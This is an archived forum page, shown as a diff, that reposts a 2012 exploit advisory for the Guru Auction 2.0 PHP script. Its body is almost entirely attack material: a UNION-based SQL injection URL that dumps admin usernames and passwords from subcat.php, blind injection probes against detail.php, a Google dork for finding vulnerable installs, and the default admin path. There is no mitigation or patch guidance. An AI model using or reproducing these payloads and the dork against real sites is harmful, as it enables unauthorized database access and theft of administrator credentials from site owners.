@@ -1,0 +1,177 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>转载 Guru Auction 2.0 sql注入漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>转载 Guru Auction 2.0 sql注入漏洞</h1>
+
+<div class="meta">
+
+作者：superhei
+
+<br>
+
+发布时间：2012-12-31 22:20:48
+
+<br>
+
+浏览：3762
+
+&nbsp;&nbsp;
+
+评论：2
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">转载 Guru Auction 2.0 sql注入漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-12-31 22:20:48</span>
+<span class="meta_comments"><a href="articles-21527.html#comments">2</a></span>
+                        <span class="meta_author"><a href="members-profile-2161.html" title="superhei" rel="author" class="article-meta-data"><i class="fa fa-user"></i>superhei</a></span>
+                        <span class="meta_eyes">3762</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">)&nbsp; &nbsp;)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;(&nbsp; &nbsp;(&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;(&nbsp; &nbsp;(&nbsp; &nbsp; (&nbsp; &nbsp;&nbsp; &nbsp; )&nbsp; &nbsp;&nbsp;&nbsp;)<br>
+&nbsp;&nbsp;( /(( /( (&nbsp; &nbsp;&nbsp; &nbsp; ( /(&nbsp;&nbsp;(&nbsp; &nbsp;&nbsp; &nbsp; (&nbsp; &nbsp; (&nbsp; &nbsp;&nbsp;&nbsp;)\ ))\ )&nbsp; &nbsp;&nbsp; &nbsp;)\ ))\ ) )\ ) ( /(&nbsp;&nbsp;( /(<br>
+&nbsp;&nbsp;)\())\()))\ )&nbsp; &nbsp; )\()) )\&nbsp; &nbsp;&nbsp; &nbsp;)\&nbsp; &nbsp;)\&nbsp; &nbsp;(()/(()/(&nbsp;&nbsp;(&nbsp;&nbsp;(()/(()/((()/( )\()) )\())<br>
+ ((_)((_)\(()/(&nbsp; &nbsp;((_)((((_)(&nbsp;&nbsp;(((_)(((_)(&nbsp;&nbsp;/(_))(_)) )\&nbsp;&nbsp;/(_))(_))/(_))(_)\|((_)\<br>
+__ ((_)((_)/(_))___ ((_)\ _ )\ )\___)\ _ )\(_))(_))_ ((_)(_))(_)) (_))&nbsp;&nbsp;_((_)_ ((_)<br>
+\ \ / / _ (_)) __\ \ / (_)_\(_)(/ __(_)_\(_) _ \|&nbsp; &nbsp;\| __| _ \ |&nbsp;&nbsp;|_ _|| \| | |/ /<br>
+ \ V / (_) || (_ |\ V / / _ \&nbsp;&nbsp;| (__ / _ \ |&nbsp; &nbsp;/| |) | _||&nbsp; &nbsp;/ |__ | | | .` | ' &lt; <br>
+&nbsp;&nbsp;|_| \___/&nbsp;&nbsp;\___| |_| /_/ \_\&nbsp;&nbsp;\___/_/ \_\|_|_\|___/|___|_|_\____|___||_|\_|_|\_\<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; .WEB.ID<br>
+-----------------------------------------------------------------------<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Guru Auction 2.0 Multiple SQL Injection Vulnerabilities<br>
+-----------------------------------------------------------------------<br>
+Author&nbsp; &nbsp;&nbsp; &nbsp;: v3n0m<br>
+Site&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;: <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fycl.sch.id%2F" target="_blank">http://ycl.sch.id/</a><br>
+Date&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;: December, 26-2012<br>
+Location&nbsp; &nbsp; : Yogyakarta, Indonesia<br>
+Time Zone&nbsp; &nbsp;: GMT +7:00<br>
+ <br>
+Application : Guru Auction 2.0<br>
+Price&nbsp; &nbsp;&nbsp; &nbsp; : $49<br>
+Vendor&nbsp; &nbsp;&nbsp; &nbsp;: <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.guruscript.com%2F" target="_blank">http://www.guruscript.com/</a><br>
+Google Dork : inurl:subcat.php?cate_id=<br>
+-----------------------------------------------------------------------<br>
+ <br>
+SQLi p0c:<br>
+~~~~~~~~~~<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdomain.tld%2F" target="_blank">http://domain.tld/</a>[path]/subcat.php?cate_id=-9999+union+all+select+null,group_concat(user_name,char(58),password),null+from+admin--<br>
+ <br>
+ <br>
+Blind SQLi p0c:<br>
+~~~~~~~~~~<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdomain.tld%2F" target="_blank">http://domain.tld/</a>[path]/detail.php?item_id=575+AND+SUBSTRING(@@version,1,1)=5 &lt;&lt; true<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdomain.tld%2F" target="_blank">http://domain.tld/</a>[path]/detail.php?item_id=575+AND+SUBSTRING(@@version,1,1)=4 &lt;&lt; false<br>
+ <br>
+ <br>
+Default Admin Page:<br>
+~~~~~~~~~~<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdomain.tld%2F" target="_blank">http://domain.tld/</a>[path]/admin/<br>
+ <br>
+-----------------------------------------------------------------------<br>
+ <br>
+Thanks:<br>
+ <br>
+LeQhi, lingah, Ozie, m4rc0, g0nz, L1ntang, GheMaX, chainloader, SakitJiwa, Susant, dextone, drubicza, f4c0</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-2161.html"><span>superhei</span></a><span class="posts">3篇文章</span><span class="posts">80篇回复</span><span class="verify"><img src="/images/certification.png" alt="80vul安全团队" title="80vul安全团队"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
